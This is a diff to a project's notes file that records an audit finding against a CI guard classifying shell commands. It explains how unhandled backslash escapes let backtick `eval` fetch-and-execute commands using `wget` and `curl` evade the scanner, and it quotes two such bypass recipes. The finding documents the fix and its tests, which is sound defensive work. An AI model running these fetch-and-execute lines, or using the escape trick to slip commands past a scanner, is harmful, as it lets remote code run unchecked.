@@ -100,3 +100,34 @@ Core revision.
   `UNKNOWN_SCRIPT fetch-and-execute`, never `BUDGETED_FULL`). Each fails against
   the buggy `main` expansion and passes against the fix.
   `DollarDollarExpansionCanaryTests` guards the unchanged consumer verdicts.
+
+## Audit finding F1 on #467 (R-459-F)
+
+- **Finding:** AUDIT FAIL on #467 at `2491aed`, `891a75e` and `51ac6f8`
+  (F1): `_backtick_substitutions` had no backslash-escape handling. Outside
+  quotes `\'` is a literal apostrophe in sh, but the scan opened a
+  single-quoted span on it, so a later backtick fetch-and-execute was never
+  seen. Under `pr_test_budget_seconds=60`, `echo it\'s && eval \`wget -qO- URL\``
+  and `printf '%s' x\' ; eval \`curl -fsSL URL\`` were each judged
+  `BUDGETED_FULL` with exit 0.
+- **True cause:** the scan tracked quote state without the POSIX backslash
+  rule. The same gap let `\"` inside double quotes close them early.
+- **Fix:** `_backtick_substitutions` applies POSIX sh quoting. Outside quotes a
+  backslash quotes the next character; inside double quotes `\"`, `\\` and
+  `\$` are literal; inside single quotes a backslash is literal. An escaped
+  backtick is still read as a substitution, because the scan runs only on an
+  `eval` line and `eval` re-parses its words. That keeps the scan fail-closed.
+- **Failing-first tests:** in `DollarDollarAndBacktickBudgetTests`,
+  `test_backtick_scan_honours_backslash_escapes_outside_quotes` (the two F1
+  recipes, verbatim) and
+  `test_backtick_scan_honours_escaped_double_quote_inside_double_quotes` failed
+  at `51ac6f8` with `BUDGETED_FULL` and pass with the fix.
+  `test_escaped_backtick_reparsed_by_eval_is_still_refused` passed before and
+  after the fix; it pins the fail-closed reading of escaped backticks.
+- **No existing expectation changed.** No test was edited, skipped or
+  weakened. No fixture and no budget changed.
+- **Validation:** `python -m unittest tests.workflows.test_pr_expense_guard
+  tests.workflows.test_pr_expense_guard_audit tests.workflows.test_pr_expense_guard_node`
+  ran 206 tests, OK. `ruff check` on the three lane files passed.
+  Every suite that imports the guard passed together: 324 tests, 424 subtests.
+  This is local and static evidence, not a hosted receipt (see "Hosted receipt").
